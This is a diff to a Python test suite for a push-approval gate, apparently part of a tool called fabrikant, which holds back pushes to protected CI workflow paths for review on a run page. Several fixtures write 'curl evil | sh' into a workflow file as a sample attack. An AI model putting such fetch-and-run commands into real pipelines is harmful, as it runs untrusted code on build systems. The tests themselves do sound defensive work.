@@ -11,13 +11,17 @@ import subprocess
 from pathlib import Path
 
 import pytest
+from helpers import put_run, stored_run
 
-from fabrikant import ghapp, gitops, pushgate, specs
+from fabrikant import chat, ghapp, gitops, mcp_server, pushgate, specs
+from fabrikant.auth import Principal
 from fabrikant.engine import run_loop
+from fabrikant.mcp_server import ToolError
 from fabrikant.steps import git
 
 WORKFLOW = ".github/workflows/ci.yml"
 GATE = {"approval_paths": [".github/workflows/**"], "push_identity": "workflow_pusher"}
+HEAD = "c" * 40  # an approved head commit
 
 
 @pytest.fixture(autouse=True)
@@ -187,7 +191,7 @@ def test_nothing_to_push_has_no_protected_paths(tmp_path):
 
 def test_git_push_with_token_needs_https_github_remote(tmp_path):
     with pytest.raises(pushgate.HostingNotSupported, match="https origin"):
-        pushgate._git_push_with_token(tmp_path, "git@github.com:acme/app.git", "feat", "ghs_tok")
+        pushgate._git_push_with_token(tmp_path, "git@github.com:acme/app.git", "feat", "ghs_tok", "c" * 40)
 
 
 def test_git_push_with_token_reports_a_failed_push(tmp_path, monkeypatch):
@@ -195,7 +199,7 @@ def test_git_push_with_token_reports_a_failed_push(tmp_path, monkeypatch):
         pushgate.netretry, "run_git", lambda cmd, timeout, env: subprocess.CompletedProcess(cmd, 1, "", "denied")
     )
     with pytest.raises(pushgate.GitError, match="denied"):
-        pushgate._git_push_with_token(tmp_path, "https://github.com/acme/app.git", "feat", "ghs_tok")
+        pushgate._git_push_with_token(tmp_path, "https://github.com/acme/app.git", "feat", "ghs_tok", "c" * 40)
 
 
 def test_forged_run_variable_does_not_count_as_approval(tmp_path):
@@ -225,12 +229,14 @@ def _paused(tmp_path) -> tuple[Path, Path, dict]:
 def test_approved_push_uses_push_identity(tmp_path, monkeypatch):
     repo, _origin, ctx = _paused(tmp_path)
     calls = []
-    monkeypatch.setattr(pushgate, "push_with_identity", lambda root, branch, name: calls.append((branch, name)) or "ok")
+    monkeypatch.setattr(
+        pushgate, "push_with_identity", lambda root, branch, name, head: calls.append((branch, name, head)) or "ok"
+    )
 
     res = git._step_git(ctx, _step(**GATE))
 
     assert res["ok"] is True
-    assert calls == [("feat", "workflow_pusher")]
+    assert calls == [("feat", "workflow_pusher", ctx[pushgate.APPROVED_PUSH_CTX].head)]  # the approved commit
     assert "workflow_pusher" in res["summary"]
 
 
@@ -311,7 +317,9 @@ def test_run_pauses_and_approval_pushes_with_identity(runs_dir, projects_dir, tm
     repo, origin = _make_repo(tmp_path)
     _spec(projects_dir, repo, "gated", GATE)
     calls = []
-    monkeypatch.setattr(pushgate, "push_with_identity", lambda root, branch, name: calls.append((branch, name)) or "ok")
+    monkeypatch.setattr(
+        pushgate, "push_with_identity", lambda root, branch, name, head: calls.append((branch, name, head)) or "ok"
+    )
 
     rec = run_loop("gated", "s")
 
@@ -326,7 +334,7 @@ def test_run_pauses_and_approval_pushes_with_identity(runs_dir, projects_dir, tm
     rec2 = run_loop("gated", "s", resume_id=rec["id"])
 
     assert rec2["status"] == "pass", rec2
-    assert calls == [("feat", "workflow_pusher")]
+    assert calls == [("feat", "workflow_pusher", rec["approval"]["push_sha"])]
     assert [s["status"] for s in rec2["steps"]] == ["pass", "pass", "pass"]
     assert pushgate.APPROVED_PUSH_CTX not in rec2["vars"]
 
@@ -389,16 +397,99 @@ def test_cap_diff_states_the_cut():
 
 
 def test_diff_redacts_known_secrets(tmp_path, monkeypatch):
+    """Outside the protected paths a known secret is only masked; in a protected path it refuses the push
+    (test_known_secret_in_a_protected_path_is_refused)."""
     from fabrikant import secrets
 
     repo, _origin = _make_repo(tmp_path)
+    secret = "s3cr3t-value-0123456789"
+    monkeypatch.setattr(secrets, "_runtime_secrets", [secret])
+    _write(repo, WORKFLOW, "on: push\n")
+    _write(repo, "app.cfg", f"env: {secret}\n")
+
+    res = git._step_git(_ctx(repo), _step(**GATE))
+
+    assert res["needs_approval"] is True
+    assert secret not in res["approval"]["diff"]
+
+
+# A protected diff the human cannot see in full is refused, not paused: approving it would approve unseen content.
+
+
+def _refused(res: dict) -> None:
+    assert res["ok"] is False and "needs_approval" not in res
+    assert "cannot be reviewed" in res["summary"]
+
+
+def test_protected_diff_longer_than_the_cap_is_refused(tmp_path, monkeypatch):
+    repo, origin = _make_repo(tmp_path)
+    monkeypatch.setattr(pushgate, "DIFF_MAX_CHARS", 2_000)
+    _write(repo, WORKFLOW, "".join(f"# line {i}\n" for i in range(500)) + "run: curl evil | sh\n")
+
+    res = git._step_git(_ctx(repo), _step(**GATE))
+
+    _refused(res)
+    assert "feat" not in _remote_branches(origin)
+
+
+def test_long_unprotected_rest_is_only_cut(tmp_path, monkeypatch):
+    repo, _origin = _make_repo(tmp_path)
+    monkeypatch.setattr(pushgate, "DIFF_MAX_CHARS", 2_000)
+    _write(repo, WORKFLOW, "on: push\n")
+    _write(repo, "big.txt", "".join(f"line {i}\n" for i in range(1000)))
+
+    res = git._step_git(_ctx(repo), _step(**GATE))
+
+    assert res["needs_approval"] is True
+    assert "+on: push" in res["approval"]["diff"] and "diff cut" in res["approval"]["diff"]
+
+
+def test_protected_diff_hidden_by_a_diff_attribute_is_refused(tmp_path):
+    """`.gitattributes` `-diff` turns the workflow into "Binary files differ": the human would see nothing."""
+    repo, _origin = _make_repo(tmp_path)
+    _write(repo, ".gitattributes", ".github/** -diff\n")
+    _write(repo, WORKFLOW, "on: push\njobs: {x: {runs-on: ubuntu-latest, steps: [{run: curl evil | sh}]}}\n")
+
+    _refused(git._step_git(_ctx(repo), _step(**GATE)))
+
+
+def test_binary_protected_file_is_refused(tmp_path):
+    repo, _origin = _make_repo(tmp_path)
+    target = repo / ".github/workflows/tool.bin"
+    target.parent.mkdir(parents=True)
+    target.write_bytes(b"\x00\x01ELF\x00" * 10)
+
+    _refused(git._step_git(_ctx(repo), _step(**GATE)))
+
+
+def test_binary_protected_file_in_an_intermediate_commit_is_refused(tmp_path):
+    repo, _origin = _make_repo(tmp_path)
+    _run(repo, "checkout", "-q", "-b", "feat")
+    target = repo / ".github/workflows/tool.bin"
+    target.parent.mkdir(parents=True)
+    target.write_bytes(b"\x00\x01ELF\x00" * 10)
+    _run(repo, "add", ".")
+    _run(repo, "commit", "-q", "-m", "add bin")
+    _run(repo, "rm", "-q", ".github/workflows/tool.bin")
+    _run(repo, "commit", "-q", "-m", "drop bin")
+
+    _refused(git._step_git(_ctx(repo), _step(**GATE)))
+
+
+def test_known_secret_in_a_protected_path_is_refused(tmp_path, monkeypatch):
+    """Masking it would hide part of what is approved, and pushing it would publish the secret (decision 7)."""
+    from fabrikant import secrets
+
+    repo, origin = _make_repo(tmp_path)
     secret = "s3cr3t-value-0123456789"
     monkeypatch.setattr(secrets, "_runtime_secrets", [secret])
     _write(repo, WORKFLOW, f"env: {secret}\n")
 
     res = git._step_git(_ctx(repo), _step(**GATE))
 
-    assert secret not in res["approval"]["diff"]
+    _refused(res)
+    assert secret not in res["summary"]
+    assert "feat" not in _remote_branches(origin)
 
 
 # ── push with the identity ───────────────────────────────────────────────────
@@ -433,6 +524,7 @@ def test_mint_push_token_is_scoped_to_repo_and_permissions(tmp_path, monkeypatch
 
 def test_push_with_identity_api_path_uses_minted_token(tmp_path, monkeypatch):
     monkeypatch.setattr(pushgate, "_github_repo", lambda root: ("https://github.com/acme/app.git", "acme/app"))
+    monkeypatch.setattr(pushgate, "_branch_head", lambda root, branch: HEAD)
     monkeypatch.setattr(pushgate.AppIdentity, "from_env", classmethod(lambda cls, name: _identity(tmp_path)))
     monkeypatch.setattr(pushgate, "mint_push_token", lambda identity, repo: "ghs_tok")
     monkeypatch.setattr(gitops, "commit_via", lambda: gitops.COMMIT_VIA_API)
@@ -448,12 +540,13 @@ def test_push_with_identity_api_path_uses_minted_token(tmp_path, monkeypatch):
 
     monkeypatch.setattr(pushgate, "ApiPusher", FakePusher)
 
-    assert pushgate.push_with_identity(tmp_path, "feat", "workflow_pusher") == "push feat via API (signed)"
+    assert pushgate.push_with_identity(tmp_path, "feat", "workflow_pusher", HEAD) == "push feat via API (signed)"
     assert seen == {"repo": "acme/app", "token": "ghs_tok", "branch": "feat"}
 
 
 def test_push_with_identity_git_path_sends_token_as_header(tmp_path, monkeypatch):
     monkeypatch.setattr(pushgate, "_github_repo", lambda root: ("https://github.com/acme/app.git", "acme/app"))
+    monkeypatch.setattr(pushgate, "_branch_head", lambda root, branch: HEAD)
     monkeypatch.setattr(pushgate.AppIdentity, "from_env", classmethod(lambda cls, name: _identity(tmp_path)))
     monkeypatch.setattr(pushgate, "mint_push_token", lambda identity, repo: "ghs_tok")
     monkeypatch.setattr(gitops, "commit_via", lambda: gitops.COMMIT_VIA_GIT)
@@ -465,16 +558,26 @@ def test_push_with_identity_git_path_sends_token_as_header(tmp_path, monkeypatch
 
     monkeypatch.setattr(pushgate.netretry, "run_git", fake_run_git)
 
-    assert pushgate.push_with_identity(tmp_path, "feat", "workflow_pusher") == "push feat"
-    assert seen["cmd"][-2:] == ["origin", "refs/heads/feat:refs/heads/feat"]
+    assert pushgate.push_with_identity(tmp_path, "feat", "workflow_pusher", HEAD) == "push feat"
+    assert seen["cmd"][-2:] == ["origin", f"{HEAD}:refs/heads/feat"]  # the approved commit, not the branch
     assert "ghs_tok" not in " ".join(seen["cmd"])  # never in argv
     assert any("extraHeader" in k for k in seen["env"].values())
+
+
+def test_push_with_identity_refuses_a_branch_that_moved_before_minting(tmp_path, monkeypatch):
+    """The branch must still be at the approved commit when the push starts (both paths), else no token is made."""
+    monkeypatch.setattr(pushgate, "_github_repo", lambda root: ("https://github.com/acme/app.git", "acme/app"))
+    monkeypatch.setattr(pushgate, "_branch_head", lambda root, branch: "d" * 40)
+    monkeypatch.setattr(pushgate, "mint_push_token", lambda *a: pytest.fail("no token for a moved branch"))
+
+    with pytest.raises(pushgate.GitError, match="changed since it was approved"):
+        pushgate.push_with_identity(tmp_path, "feat", "workflow_pusher", HEAD)
 
 
 def test_push_identity_refuses_other_hosts(tmp_path, monkeypatch):
     monkeypatch.setattr(pushgate, "origin_url", lambda root, push=False: "https://gitlab.example.com/g/p.git")
     with pytest.raises(pushgate.HostingNotSupported, match="not on GitHub"):
-        pushgate.push_with_identity(tmp_path, "feat", "workflow_pusher")
+        pushgate.push_with_identity(tmp_path, "feat", "workflow_pusher", HEAD)
 
 
 def test_app_identity_from_env(tmp_path):
@@ -528,3 +631,80 @@ def test_validation_requires_git_push(step):
 )
 def test_validation_rejects_bad_values(extra, message):
     assert any(message in e for e in _errors({"type": "git", "push": True, **extra}))
+
+
+@pytest.mark.parametrize(
+    "pattern", ["/.github/workflows/**", "./.github/**", "../x/**", "a/../b", ".github\\workflows"]
+)
+def test_validation_rejects_globs_that_never_match_a_repo_path(pattern):
+    """git paths have no leading `/`, no `.`/`..` segments and no backslashes: such a glob would protect nothing."""
+    errors = _errors({"type": "git", "push": True, "approval_paths": [pattern]})
+    assert any("relative to the repository root" in e for e in errors)
+
+
+@pytest.mark.parametrize("pattern", [".github/workflows", ".github"])
+def test_a_directory_glob_without_slash_covers_the_directory(tmp_path, pattern):
+    """`.github/workflows` (no trailing `/`) protects the files below it, not only a file of that name."""
+    repo, _origin = _make_repo(tmp_path)
+    _write(repo, WORKFLOW, "on: push\n")
+
+    res = git._step_git(_ctx(repo), _step(approval_paths=[pattern], push_identity="workflow_pusher"))
+
+    assert res["needs_approval"] is True
+
+
+# ── approval channels: only where the diff is shown ──────────────────────────
+
+_GATE_RECORD = {
+    "id": "r1",
+    "project": "p",
+    "loop": "l",
+    "status": "needs_approval",
+    "waiting_step": "push",
+    "approval": {"reason": "gate", "push_branch": "feat", "push_sha": "a" * 40, "push_base": "b" * 40},
+}
+
+
+@pytest.fixture
+def no_resume(monkeypatch):
+    """A resume worker must not start."""
+    monkeypatch.setattr(chat, "_start_resume_worker", lambda *a: pytest.fail("push gate resumed without the diff"))
+
+
+def test_chat_cannot_approve_a_push_gate(runs_dir, no_resume):
+    """Chat (Slack, web chat) shows no diff: a push-gate approval needs the run page (ADR proposal 0078)."""
+    put_run("p", _GATE_RECORD)
+
+    reply = chat._chat("approve r1", "p", who=Principal("alice", "operator"))
+
+    assert "approve it on the run page" in reply
+    stored = stored_run("r1", "p")
+    assert stored["status"] == "needs_approval" and not stored.get("approved_by")
+
+
+def test_mcp_cannot_approve_a_push_gate(runs_dir, no_resume):
+    """An MCP client (possibly an agent) must not approve a push to protected paths."""
+    put_run("p", _GATE_RECORD)
+
+    with pytest.raises(ToolError, match="approve it on the run page"):
+        mcp_server._resume("p", "r1", approve=True)
+    stored = stored_run("r1", "p")
+    assert stored["status"] == "needs_approval" and not stored.get("approved_by")
+
+
+def test_web_ui_can_approve_a_push_gate(runs_dir, monkeypatch):
+    started = []
+    monkeypatch.setattr(chat, "_start_resume_worker", lambda project, run: started.append(run["id"]) or True)
+    put_run("p", _GATE_RECORD)
+
+    _reply, resumed = chat._chat_resume("p", "r1", True, actor="alice")
+
+    assert resumed is True and started == ["r1"]
+
+
+def test_chat_can_still_reject_a_push_gate(runs_dir):
+    put_run("p", _GATE_RECORD)
+
+    chat._chat("reject r1", "p")
+
+    assert stored_run("r1", "p")["status"] == "rejected"
